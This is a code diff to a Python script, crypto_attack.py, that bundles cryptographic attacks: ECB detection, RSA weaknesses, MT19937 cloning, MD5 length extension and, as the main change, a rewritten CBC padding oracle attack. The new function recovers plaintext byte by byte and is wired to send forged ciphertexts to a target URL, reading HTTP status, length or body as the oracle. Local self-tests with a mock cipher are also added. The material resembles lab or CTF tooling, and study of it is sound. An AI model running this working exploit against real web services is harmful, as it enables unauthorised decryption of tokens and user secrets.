@@ -1,7 +1,7 @@
 #!/usr/bin/env python3
 # -*- coding: utf-8 -*-
 """crypto_attack.py — ECB 检测 / RSA 共享素数 / RSA 小指数 / MT19937 克隆 / CBC padding oracle / MD5 长度扩展"""
-import argparse, json, math, re, struct, sys, urllib.request
+import argparse, json, math, re, struct, sys, urllib.request, urllib.error
 
 def ecb_detect(data: bytes, bs=16):
     blocks = [data[i:i+bs] for i in range(0, len(data)-bs+1, bs)]
@@ -106,8 +106,53 @@ def md5_extend(digest_hex, orig_len, append: bytes):
     new_hash = b"".join(struct.pack("<I", x) for x in state).hex()
     return {"new_hash": new_hash, "glue_hex": glue.hex(), "append_hex": append.hex(), "new_message_hex": (glue + append).hex(), "new_message_len": total_len}
 
+def _pkcs7_unpad(pt: bytes):
+    if not pt: raise ValueError("empty plaintext")
+    pad = pt[-1]
+    if pad < 1 or pad > len(pt) or pt[-pad:] != bytes([pad]) * pad: raise ValueError("invalid padding")
+    return pt[:-pad]
+
+def padding_oracle_decrypt(ct: bytes, bs: int, oracle, log=None):
+    """CBC padding oracle 恢复明文（逐字节）。oracle(candidate_ciphertext) -> bool。"""
+    if bs < 2: raise ValueError("block size must be >= 2")
+    if len(ct) < 2 * bs or len(ct) % bs: raise ValueError("ciphertext must be >=2 blocks and a multiple of block size")
+    blocks = [ct[i:i+bs] for i in range(0, len(ct), bs)]
+    plain_blocks = []
+    queries = 0
+    for bi in range(len(blocks) - 1, 0, -1):
+        C = blocks[bi]; Cprev = blocks[bi - 1]; P = bytearray(bs)
+        for pad in range(1, bs + 1):
+            pos = bs - pad
+            found = None
+            for g in range(256):
+                cc = bytearray(C)
+                # 已恢复的位置 j>pos 设置中间值 = pad：C'[j] = C[j] ^ P[j] ^ pad
+                for j in range(pos + 1, bs):
+                    cc[j] = C[j] ^ P[j] ^ pad
+                cc[pos] = C[pos] ^ g ^ pad
+                cand = b"".join(blocks[:bi-1]) + bytes(cc) + C
+                queries += 1
+                if oracle(cand):
+                    if pad == 1 and pos > 0:
+                        # 排除原本为 0x02 padding 的假阳性：翻转前一个字节仍有效才是真正 0x01
+                        test = bytearray(cc); test[pos - 1] ^= 0x01
+                        cand2 = b"".join(blocks[:bi-1]) + bytes(test) + C
+                        queries += 1
+                        if not oracle(cand2): continue
+                    found = g; break
+            if found is None:
+                raise RuntimeError(f"padding oracle failed at block {bi} byte {pos}")
+            P[pos] = found
+            if log: log(f"block={bi} pos={pos} pad={pad} byte=0x{found:02x} queries={queries}")
+        # P[pos]=g = C'[pos]^C[pos]^pad；中间值 I = C ^ P；明文 = I ^ Cprev
+        plain_blocks.insert(0, bytes(C[j] ^ P[j] ^ Cprev[j] for j in range(bs)))
+    full = b"".join(plain_blocks)
+    try: clean = _pkcs7_unpad(full)
+    except ValueError: clean = full
+    return {"plaintext_hex": full.hex(), "plaintext": full.decode("utf-8", "replace"),
+            "unpadded_hex": clean.hex(), "unpadded": clean.decode("utf-8", "replace"), "queries": queries}
+
 def padding_oracle(args):
-    import time
     url = args.url; token = bytearray.fromhex(args.token); bs = args.block
     param = args.token_param or "ct"; mode = args.mode or "status"; match = args.match or ""
     def valid(ct):
@@ -117,30 +162,15 @@ def padding_oracle(args):
                 body = r.read().decode("utf-8", "replace"); status = r.getcode(); ln = len(body)
         except urllib.error.HTTPError as e:
             body = e.read().decode("utf-8", "replace"); status = e.code; ln = len(body)
-        except Exception as e:
+        except Exception:
             return False
         if mode == "status": return status == int(match or 200)
         if mode == "length": return ln == int(match)
+        if mode == "body": return match in body if match else False
         return (match in body) if match else ("error" not in body.lower())
-    blocks = [token[i:i+bs] for i in range(0, len(token), bs)]
-    if len(blocks) < 2: raise SystemExit("need at least 2 blocks")
-    prev = bytearray(bs); plain = bytearray()
-    for bi in range(len(blocks)-1, 0, -1):
-        C = blocks[bi]; P = bytearray(bs)
-        for pad in range(1, bs+1):
-            pos = bs - pad
-            for g in range(256):
-                cc = bytearray(C); cc[pos] = C[pos] ^ g ^ pad
-                for j in range(pos+1, bs): cc[j] ^= pad
-                cand = b"".join(blocks[:bi-1]) + bytes(prev[:bs]) if False else b"".join(blocks[:bi-1]) + bytes(cc) + blocks[bi]
-                if valid(cand):
-                    P[pos] = g; break
-            if pos > 0:
-                # 修正：将已恢复位置继续满足 pad+1 的 XOR 目标
-                pass
-        plain = bytes(x ^ y for x, y in zip(P, blocks[bi-1])) + plain
-        prev = bytes(x ^ y for x, y in zip(P, blocks[bi-1]))
-    return {"plaintext_hex": plain.hex(), "plaintext": plain.decode("utf-8", "replace")}
+    res = padding_oracle_decrypt(bytes(token), bs, valid, log=(lambda msg: print(msg, file=sys.stderr)))
+    res["url"] = url; res["block"] = bs
+    return res
 
 def selftest():
     import hashlib
@@ -156,7 +186,32 @@ def selftest():
     # glue not known from result for verification: recompute using md5_padding
     glue = md5_padding(len(secret + b"user=guest"))
     assert hashlib.md5(secret + b"user=guest" + glue + b"&admin=1").hexdigest() == res["new_hash"]
-    return {"ok": True, "selftest": ["ecb", "rsa-small-e", "mt19937-clone", "md5-length-extend"]}
+    # padding oracle: 用本地假 CBC 块密码验证完整逐字节恢复
+    _d = lambda blk: bytes(b ^ 0xA5 for b in blk)
+    bs = 16
+    C1 = bytes(range(16))
+    P1 = b"oracle-ok-1234" + b"\x02\x02"
+    C0 = bytes(a ^ b for a, b in zip(_d(C1), P1))
+    ct = C0 + C1
+    def _mock_oracle(c):
+        bl = [c[i:i+bs] for i in range(0, len(c), bs)]
+        prev = bl[0]; pt = b""
+        for i in range(1, len(bl)):
+            pt = bytes(a ^ b for a, b in zip(_d(bl[i]), prev)); prev = bl[i]
+        pad = pt[-1] if pt else 0
+        return 1 <= pad <= bs and pt[-pad:] == bytes([pad]) * pad
+    po = padding_oracle_decrypt(ct, bs, _mock_oracle)
+    assert po["plaintext"].encode() == P1, po
+    assert po["unpadded"] == "oracle-ok-1234", po
+    # 多块（3 blocks）恢复校验
+    C2 = bytes(reversed(range(16)))
+    P2 = b"second-block!!" + b"\x02\x02"  # 14 bytes + 2 pad = 16
+    # 调整 C1 使 D(C2)^C1 = P2，同时保留前一块 C0 可解（P1 任意，不影响 padding 校验）
+    C1b = bytes(a ^ b for a, b in zip(_d(C2), P2))
+    C0b = bytes(a ^ b for a, b in zip(_d(C1b), P1))
+    po3 = padding_oracle_decrypt(C0b + C1b + C2, bs, _mock_oracle)
+    assert po3["plaintext"].encode() == P1 + P2, po3
+    return {"ok": True, "selftest": ["ecb", "rsa-small-e", "mt19937-clone", "md5-length-extend", "padding-oracle"]}
 
 def main():
     ap = argparse.ArgumentParser(); sub = ap.add_subparsers(dest="mode", required=True)
